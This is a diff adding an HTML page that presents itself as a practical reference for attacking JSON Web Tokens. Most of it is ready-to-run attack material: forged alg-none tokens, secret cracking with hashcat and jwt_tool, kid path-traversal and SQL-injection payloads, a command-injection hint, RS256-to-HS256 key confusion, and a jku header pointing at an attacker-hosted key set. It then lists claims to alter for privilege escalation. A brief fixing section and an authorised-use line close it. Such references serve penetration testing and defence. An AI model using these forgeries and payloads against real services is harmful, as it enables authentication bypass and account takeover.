@@ -1,0 +1,277 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>JSON Web Tokens — Reference</title>
+<style>
+:root{
+  --bg:#0a0e14; --panel:#0f1620; --panel2:#0c121b; --code:#070b11;
+  --border:#1c2838; --text:#c9d4df; --muted:#7f8c9b; --soft:#9fb0c0;
+  --accent:#2bd4a0; --accent-d:#1f8f5f; --amber:#e0a54a; --blue:#6cb6ff;
+  --sidebar:272px;
+}
+body.light{
+  --bg:#f5f7fa; --panel:#ffffff; --panel2:#eef1f5; --code:#f4f6f9;
+  --border:#d7dde4; --text:#1b232b; --muted:#5a6672; --soft:#36424e;
+  --accent:#0f8f5f; --accent-d:#0f8f5f; --amber:#b5771a; --blue:#1769c0;
+}
+*{box-sizing:border-box}
+html{scroll-behavior:smooth}
+body{margin:0;background:var(--bg);color:var(--text);
+  font:15px/1.6 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;}
+code,pre{font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,"Liberation Mono",monospace}
+a{color:var(--accent);text-decoration:none} a:hover{text-decoration:underline}
+
+#sidebar{position:fixed;top:0;left:0;width:var(--sidebar);height:100vh;overflow-y:auto;
+  background:var(--panel2);border-right:1px solid var(--border);padding:16px 14px 40px;}
+#sidebar .brand{font-weight:700;font-size:16px;color:var(--text);margin:2px 6px}
+#sidebar .brand span{color:var(--accent)}
+#sidebar .tag{display:block;color:var(--muted);font-size:11px;margin:0 6px 12px}
+.toolbar{display:flex;gap:6px;margin:0 2px 10px}
+.toolbar button{flex:1;background:var(--code);border:1px solid var(--border);color:var(--soft);
+  border-radius:8px;padding:7px;font-size:12px;cursor:pointer}
+.toolbar button:hover{color:var(--accent);border-color:var(--accent-d)}
+#filter{width:100%;padding:8px 10px;margin:0 0 10px;border-radius:8px;border:1px solid var(--border);
+  background:var(--code);color:var(--text);font-size:13px;outline:none}
+#filter:focus{border-color:var(--accent-d)}
+.chips{display:flex;flex-wrap:wrap;gap:5px;margin:0 2px 12px}
+.chip{background:var(--code);border:1px solid var(--border);color:var(--muted);border-radius:20px;
+  padding:3px 10px;font-size:11.5px;cursor:pointer;user-select:none}
+.chip:hover{color:var(--text)}
+.chip.on{background:#10251d;color:var(--accent);border-color:var(--accent-d)}
+body.light .chip.on{background:#e3f3ec}
+#nav a{display:block;padding:5px 10px;border-radius:7px;color:var(--soft);font-size:13.5px;border-left:2px solid transparent}
+#nav a.sub{padding-left:22px;font-size:12.5px;color:var(--muted)}
+#nav a:hover{background:var(--panel);text-decoration:none;color:var(--text)}
+#nav a.active{background:#10251d;color:var(--accent);border-left-color:var(--accent)}
+body.light #nav a.active{background:#e3f3ec}
+#nav a.hidden{display:none}
+
+main{margin-left:var(--sidebar);max-width:1000px;padding:34px 48px 120px}
+.hero{border:1px solid var(--border);background:var(--panel);border-radius:14px;padding:22px 24px;margin-bottom:28px}
+.hero h1{margin:0 0 4px;font-size:26px;color:var(--text)}
+.hero .sub{color:var(--accent);font-weight:600;font-size:14px}
+.hero .meta{color:var(--muted);font-size:12.5px;margin-top:6px}
+
+h1:not(.title){font-size:21px;color:var(--text);margin:40px 0 14px;padding-bottom:9px;border-bottom:1px solid var(--border);scroll-margin-top:20px}
+h1:not(.title)::before{content:"";display:inline-block;width:9px;height:18px;background:var(--accent);border-radius:2px;margin-right:11px;vertical-align:-3px}
+h2{font-size:16px;color:var(--text);margin:26px 0 10px;scroll-margin-top:20px}
+h3{font-size:13.5px;color:var(--accent);margin:18px 0 8px;text-transform:uppercase;letter-spacing:.6px}
+strong{color:var(--text)}
+ul,ol{padding-left:22px} li{margin:4px 0}
+
+.codewrap{position:relative;margin:12px 0}
+pre{background:var(--code);border:1px solid var(--border);border-left:3px solid var(--accent-d);
+  border-radius:10px;padding:14px 16px;overflow-x:auto;margin:0;font-size:12.6px;line-height:1.55}
+pre code{color:var(--text);white-space:pre}
+.ln{display:block}
+.c-cmt{color:var(--muted)}
+.lbl-con{color:var(--accent);font-weight:700}
+.lbl-sin{color:var(--amber);font-weight:700}
+.lbl-alt{color:var(--blue);font-weight:700}
+:not(pre)>code{background:var(--panel2);color:var(--accent);padding:2px 6px;border-radius:5px;font-size:12.5px;border:1px solid var(--border)}
+.copy{position:absolute;top:8px;right:8px;background:var(--panel);color:var(--soft);border:1px solid var(--border);
+  border-radius:7px;font-size:11px;padding:4px 9px;cursor:pointer;opacity:.5;transition:.15s}
+.codewrap:hover .copy{opacity:1}
+.copy:hover,.copy.ok{color:var(--accent);border-color:var(--accent-d)}
+
+table{border-collapse:collapse;width:100%;margin:14px 0;font-size:12.5px;display:block;overflow-x:auto}
+th{background:var(--panel2);color:var(--text);text-align:left;padding:8px 10px;border:1px solid var(--border);white-space:nowrap}
+td{padding:7px 10px;border:1px solid var(--border);color:var(--soft);vertical-align:top}
+tr:nth-child(even) td{background:var(--panel2)}
+td code{white-space:nowrap}
+
+blockquote{border-left:4px solid var(--amber);background:var(--panel2);color:var(--text);margin:14px 0;padding:10px 16px;border-radius:0 10px 10px 0}
+blockquote strong{color:var(--amber)}
+
+/* filtro por motor */
+body[class*="eng-"] .ln[data-eng]{display:none}
+body.eng-mysql .ln[data-eng="mysql"],
+body.eng-postgres .ln[data-eng="postgres"],
+body.eng-mssql .ln[data-eng="mssql"],
+body.eng-oracle .ln[data-eng="oracle"],
+body.eng-sqlite .ln[data-eng="sqlite"]{display:block}
+body[class*="eng-"] .ln.blank{display:none}
+
+#top{position:fixed;right:22px;bottom:22px;background:var(--accent);color:#06281d;border:none;width:42px;height:42px;
+  border-radius:50%;font-size:18px;cursor:pointer;display:none;box-shadow:0 6px 18px rgba(0,0,0,.4)}
+#menu{display:none}
+
+@media(max-width:860px){
+  :root{--sidebar:0px}
+  #sidebar{transform:translateX(-100%);transition:.2s;z-index:50;width:260px;box-shadow:0 0 40px rgba(0,0,0,.6)}
+  #sidebar.open{transform:none}
+  main{margin-left:0;padding:70px 20px 100px}
+  #menu{display:block;position:fixed;top:12px;left:12px;z-index:60;background:var(--panel);border:1px solid var(--border);
+    color:var(--text);border-radius:9px;padding:8px 12px;font-size:14px;cursor:pointer}
+}
+</style>
+</head>
+<body>
+<button id="menu">☰ Contents</button>
+<aside id="sidebar">
+  <div class="brand">J<span>WT</span></div>
+  <span class="tag">JWT reference · by what the header says</span>
+  <div class="toolbar">
+    <button id="theme">☀ / ☾ Theme</button>
+  </div>
+  <input id="filter" type="text" placeholder="Filter sections…" autocomplete="off">
+  <nav id="nav"></nav>
+</aside>
+<main>
+  <div class="hero">
+    <h1>JSON Web Tokens — Reference</h1>
+    <div class="sub">A token is only as good as the code that checks it</div>
+  </div>
+  <div id="content">
+<p>A practical reference for attacking <strong>JSON Web Tokens</strong>. It is organised by what you see in the header of the token and by what the server answers when you send it a broken one. Use only on systems you are authorized to test.</p>
+<h1 id="anatomy">Anatomy</h1>
+<pre><code><span class="ln">eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9 . eyJzdWIiOiJtZSIsInJvbGUiOiJtZW1iZXIifQ . 3q2-7w...</span><span class="ln">header: {"alg":"HS256","typ":"JWT"}    claims: {"sub":"me","role":"member"}    signature</span></code></pre>
+<p>Three base64url parts joined by dots. The signature covers the first two parts exactly as they are written. Five parts means the token is encrypted (JWE), which is another story.</p>
+<pre><code><span class="ln">T='eyJ...'                                             # your token</span><span class="ln">cut -d. -f1 &lt;&lt;&lt;"$T" | base64 -d 2&gt;/dev/null; echo      # header (add = signs if base64 complains)</span><span class="ln">cut -d. -f2 &lt;&lt;&lt;"$T" | base64 -d 2&gt;/dev/null; echo      # claims</span><span class="ln">python3 forge.py read "$T"</span></code></pre>
+<table>
+<thead><tr><th><code>alg</code></th><th>Signed with</th><th>Attacked through</th></tr></thead>
+<tbody>
+<tr><td><code>HS256</code>, <code>HS384</code>, <code>HS512</code></td><td>one shared secret</td><td>a guessable secret, an empty one, a secret in a file</td></tr>
+<tr><td><code>RS256</code>, <code>PS256</code></td><td>RSA: private key signs, public key checks</td><td>confusion with HS256, <code>jwk</code>, <code>jku</code>, <code>x5c</code>, a leaked key</td></tr>
+<tr><td><code>ES256</code>, <code>EdDSA</code></td><td>elliptic curves</td><td>library bugs, confusion</td></tr>
+<tr><td><code>none</code></td><td>nothing</td><td>being accepted at all</td></tr>
+</tbody>
+</table>
+<p>Where tokens travel: <code>Authorization: Bearer</code>, a cookie, a hidden field, a query string, a WebSocket message. If two are accepted, the server sometimes checks one and reads the other.</p>
+<h1 id="workflow">Workflow</h1>
+<pre><code><span class="ln">1. Read the token. What does the header say? Which claims decide what you may do?</span><span class="ln">2. Two minutes with no key at all: old signature, no signature, alg none.</span><span class="ln">3. Provoke the errors: a truncated token, a wrong signature, an unknown alg. The messages name</span><span class="ln">   the library and tell you which check failed.</span><span class="ln">4. Follow the header: HS256 -&gt; guess the secret. RS256 -&gt; find the public key. kid, jwk, jku -&gt;</span><span class="ln">   the key is chosen by the token, so choose it.</span><span class="ln">5. Cannot sign anything? Look for something that signs for you, and for a place that accepts it.</span><span class="ln">6. Once you can sign: change role, sub, id, scope, and the expiry.</span></code></pre>
+<h1 id="what-the-answer-says">What the answer says</h1>
+<table>
+<thead><tr><th>Message</th><th>Meaning</th></tr></thead>
+<tbody>
+<tr><td><code>Wrong number of segments</code>, <code>Not enough segments</code>, <code>jwt malformed</code></td><td>It is being parsed as a JWT. Good.</td></tr>
+<tr><td><code>Signature verification failed</code>, <code>invalid signature</code></td><td>The signature is checked, with the key and algorithm you expected</td></tr>
+<tr><td><code>Algorithm not allowed</code>, <code>invalid algorithm</code></td><td>There is a list of algorithms and yours is not on it</td></tr>
+<tr><td><code>"kid" empty</code>, <code>unable to lookup correct key</code></td><td>The key is chosen from the <code>kid</code></td></tr>
+<tr><td><code>Expired token</code>, <code>jwt expired</code></td><td><strong>The signature was good.</strong> Most libraries check it before the date</td></tr>
+<tr><td>A database or file error</td><td>Your header reached a query or a path</td></tr>
+<tr><td>No error and your own data</td><td>The claim you changed is not the one that matters</td></tr>
+</tbody>
+</table>
+<h1 id="with-no-key">With no key</h1>
+<h2 id="the-signature-is-not-checked">The signature is not checked</h2>
+<p>The code calls <code>decode()</code> where it should call <code>verify()</code>. It happens in every language.</p>
+<pre><code><span class="ln">python3 forge.py hs256 '{"sub":"me","role":"staff"}' --key anything</span></code></pre>
+<p>Or by hand: change the claims, re-encode the second part, keep the old third part. Try it on every route that takes the token: <code>/api/me</code> verifying says nothing about <code>/api/v1/orders</code>.</p>
+<h2 id="alg-none">alg: none</h2>
+<pre><code><span class="ln">python3 forge.py none '{"sub":"me","role":"staff"}'                     # eyJ...eyJ...   (ends in a dot)</span><span class="ln">python3 forge.py none CLAIMS --alg-name None       # and NONE, nOnE</span></code></pre>
+<table>
+<thead><tr><th>Accepted</th><th>Behind it</th></tr></thead>
+<tbody>
+<tr><td><code>none</code></td><td>the library allows unsecured tokens, or the key reached it empty</td></tr>
+<tr><td>only <code>None</code>, <code>NONE</code>, <code>nOnE</code></td><td>a hand-written filter looks for <code>none</code> in lower case, in front of a library that does not care</td></tr>
+<tr><td><code>none</code> with any signature</td><td>only "is there a third part" is checked</td></tr>
+<tr><td>the token without its last dot</td><td>some parsers prefer it that way: try both</td></tr>
+</tbody>
+</table>
+<pre><code><span class="ln">b() { openssl base64 -A | tr '+/' '-_' | tr -d '='; }</span><span class="ln">for a in none None NONE nOnE; do echo "$(printf '{"alg":"%s","typ":"JWT"}' $a | b).$(printf '{"sub":"me","role":"staff"}' | b)."; done</span></code></pre>
+<p>With jwt_tool: <code>-X a</code> (alg none), <code>-X n</code> (null signature), <code>-X b</code> (blank secret).</p>
+<h1 id="hs256">HS256</h1>
+<h2 id="a-weak-secret">A weak secret</h2>
+<p>A valid token is all it takes to test guesses offline, as fast as your machine can hash.</p>
+<pre><code><span class="ln">hashcat -a 0 -m 16500 token.txt /usr/share/wordlists/rockyou.txt</span><span class="ln">john token.txt --wordlist=/usr/share/wordlists/rockyou.txt --format=HMAC-SHA256</span><span class="ln">python3 jwt_tool.py "$T" -C -d /usr/share/wordlists/rockyou.txt</span></code></pre>
+<p>Lists worth trying before rockyou: <code>jwt.secrets.list</code> (wallarm), the name of the product, the default in its documentation (<code>your-256-bit-secret</code>, <code>secret</code>, <code>changeme</code>).</p>
+<pre><code><span class="ln">python3 forge.py hs256 '{"sub":"me","role":"staff"}' --key THE_SECRET</span></code></pre>
+<p>Also try the empty secret: a server whose secret variable is not set signs with nothing.</p>
+<h1 id="the-key-is-chosen-by-the-token">The key is chosen by the token</h1>
+<h2 id="the-kid">The kid</h2>
+<p><code>kid</code> is the key id. What matters is what the server does with it.</p>
+<table>
+<thead><tr><th>The kid is used as</th><th>Send</th><th>Sign with</th></tr></thead>
+<tbody>
+<tr><td>a file name</td><td><code>../../../../../../dev/null</code></td><td>an empty secret</td></tr>
+<tr><td>a file name</td><td>a file you can read or know: <code>/proc/sys/kernel/randomize_va_space</code> (<code>2\n</code>), a public CSS file</td><td>the exact bytes of that file</td></tr>
+<tr><td>a value in a SQL query</td><td><code>x' UNION SELECT 'zqx'-- -</code></td><td><code>zqx</code></td></tr>
+<tr><td>an argument of a command</td><td><code>x; id</code> and friends</td><td>(command injection, not signing)</td></tr>
+</tbody>
+</table>
+<pre><code><span class="ln">python3 forge.py hs256 CLAIMS --key '' --header '{"kid":"../../../../../../dev/null"}'</span><span class="ln">python3 forge.py hs256 CLAIMS --key zqx --header "{\"kid\":\"x' UNION SELECT 'zqx'-- -\"}"</span></code></pre>
+<p>A quote in the kid that produces a database error confirms the injection. You are not reading the database: you make the query return a key you already hold.</p>
+<h2 id="rs256-checked-as-hs256">RS256 checked as HS256</h2>
+<p>A server that accepts both families and calls one <code>verify(token, key)</code> with its <strong>public</strong> key will, for a token that says HS256, compute an HMAC with that public key as the secret. The public key is public.</p>
+<pre><code><span class="ln">curl -s http://TARGET/public.pem -o pub.pem          # or /.well-known/jwks.json, /jwks, the TLS certificate</span><span class="ln">python3 forge.py hs256 '{"sub":"me","role":"staff"}' --keyfile pub.pem</span></code></pre>
+<p>The bytes must be exactly the ones the server holds: same line breaks, same final newline. If it fails, try without the last newline, and with the key in the other PEM format (<code>BEGIN RSA PUBLIC KEY</code>): <code>openssl rsa -pubin -in pub.pem -RSAPublicKey_out</code>. With only a JWKS, rebuild the PEM from <code>n</code> and <code>e</code> first. No public key anywhere? Two tokens are enough to compute it (<code>rsa_sign2n</code>).</p>
+<h2 id="your-own-key">Your own key</h2>
+<p>If the header can say which key checks the token, sign with yours.</p>
+<pre><code><span class="ln">openssl genrsa -out mine.pem 2048</span><span class="ln">python3 forge.py rs256 CLAIMS --pem mine.pem --jwk                       # the public key inside the token</span><span class="ln">python3 forge.py jwks --pem mine.pem --kid mine &gt; jwks.json              # host this file somewhere</span><span class="ln">python3 forge.py rs256 CLAIMS --pem mine.pem --header '{"kid":"mine","jku":"http://ATTACKER/jwks.json"}'</span></code></pre>
+<table>
+<thead><tr><th>Header</th><th>The server</th><th>Try</th></tr></thead>
+<tbody>
+<tr><td><code>jwk</code></td><td>checks with the key embedded in the token</td><td>embed yours</td></tr>
+<tr><td><code>jku</code></td><td>downloads a key set from that address</td><td>your server. If the address is filtered: an open redirect on the allowed host, <code>allowed.host@attacker</code>, a path on the allowed host that you can write</td></tr>
+<tr><td><code>x5c</code></td><td>trusts the certificate in the token</td><td>a self-signed certificate</td></tr>
+<tr><td><code>x5u</code></td><td>downloads a certificate</td><td>your server</td></tr>
+<tr><td><code>iss</code> that is a URL</td><td>looks up the keys of the issuer</td><td>your issuer, with <code>/.well-known/openid-configuration</code></td></tr>
+</tbody>
+</table>
+<p>Even without those fields in the original token, add them: it costs one request.</p>
+<h1 id="with-a-perfect-verifier">With a perfect verifier</h1>
+<h2 id="a-token-that-is-valid-somewhere-else">A token that is valid somewhere else</h2>
+<p>When the signature, the algorithm and the key are all checked correctly, what is left is whether <strong>this</strong> token was meant for <strong>this</strong> place.</p>
+<pre><code><span class="ln">- Another service signs with the same key (same kid, same JWKS). Does it put something you</span><span class="ln">  control into a claim this service reads? A display name, a title, a role, an email.</span><span class="ln">- Does anybody check aud and iss? A token for the fan club is not a token for backstage.</span><span class="ln">- A token from the test environment, from another tenant, from before your role was removed.</span><span class="ln">- A token for one purpose (password reset, email confirmation) accepted as a session.</span></code></pre>
+<p>Compare the <code>kid</code> and the <code>iss</code> of every token the application ever gives you.</p>
+<h2 id="once-you-can-sign">Once you can sign</h2>
+<pre><code><span class="ln">role, roles, scope, admin, is_admin, group      what you are</span><span class="ln">sub, user, uid, id, email, username             who you are: try 1, 0, admin, another user's id</span><span class="ln">exp, nbf, iat                                   move the expiry forward; remove exp altogether</span></code></pre>
+<p>Claims also end up in queries, file paths and templates. A claim is input like any other.</p>
+<h1 id="reporting-and-fixing">Reporting and fixing</h1>
+<ul>
+<li>Say which check was missing, with the forged token and the request that it opened.</li>
+<li>One algorithm, set in the code and never read from the token. One key, pinned or taken from</li>
+</ul>
+<p>a fixed, trusted key set. Ignore <code>jwk</code>, <code>jku</code>, <code>x5c</code> and <code>x5u</code>.</p>
+<ul>
+<li>Treat <code>kid</code> as input: an allow list of ids, never a path or a query.</li>
+<li>Secrets for HMAC: 32 random bytes, not a word.</li>
+<li>Check <code>iss</code>, <code>aud</code> and <code>exp</code> on every token, and give each service its own key.</li>
+</ul>
+  </div>
+</main>
+<button id="top" title="Top">↑</button>
+<script>
+const content=document.getElementById('content'), nav=document.getElementById('nav');
+const heads=[...content.querySelectorAll('h1,h2')];
+heads.forEach(h=>{const a=document.createElement('a');a.href='#'+h.id;a.textContent=h.textContent;
+  if(h.tagName==='H2')a.className='sub';a.dataset.id=h.id;nav.appendChild(a);});
+const links=[...nav.querySelectorAll('a')], byId={}; links.forEach(l=>byId[l.dataset.id]=l);
+const io=new IntersectionObserver(es=>es.forEach(e=>{if(e.isIntersecting){
+  links.forEach(l=>l.classList.remove('active'));const l=byId[e.target.id];
+  if(l){l.classList.add('active');l.scrollIntoView({block:'nearest'});}}}),
+  {rootMargin:'-10% 0px -80% 0px'});
+heads.forEach(h=>io.observe(h));
+
+content.querySelectorAll('pre').forEach(pre=>{
+  const w=document.createElement('div');w.className='codewrap';
+  pre.parentNode.insertBefore(w,pre);w.appendChild(pre);
+  const b=document.createElement('button');b.className='copy';b.textContent='copy';
+  b.onclick=()=>{navigator.clipboard.writeText(pre.innerText).then(()=>{
+    b.textContent='copied';b.classList.add('ok');
+    setTimeout(()=>{b.textContent='copy';b.classList.remove('ok');},1200);}).catch(()=>{});};
+  w.appendChild(b);});
+
+const f=document.getElementById('filter');
+f.addEventListener('input',()=>{const q=f.value.trim().toLowerCase();
+  links.forEach(l=>l.classList.toggle('hidden', q && !l.textContent.toLowerCase().includes(q)));});
+
+const KEY='websec-reference-theme';
+try{if(localStorage.getItem(KEY)==='light')document.body.classList.add('light');}catch(_){}
+document.getElementById('theme').onclick=()=>{
+  document.body.classList.toggle('light');
+  try{localStorage.setItem(KEY, document.body.classList.contains('light')?'light':'dark');}catch(_){}
+};
+
+const topBtn=document.getElementById('top');
+addEventListener('scroll',()=>{topBtn.style.display=scrollY>500?'block':'none';});
+topBtn.onclick=()=>scrollTo({top:0,behavior:'smooth'});
+const menu=document.getElementById('menu'), sb=document.getElementById('sidebar');
+menu.onclick=()=>sb.classList.toggle('open');
+nav.addEventListener('click',e=>{if(e.target.tagName==='A')sb.classList.remove('open');});
+</script>
+</body>
+</html>
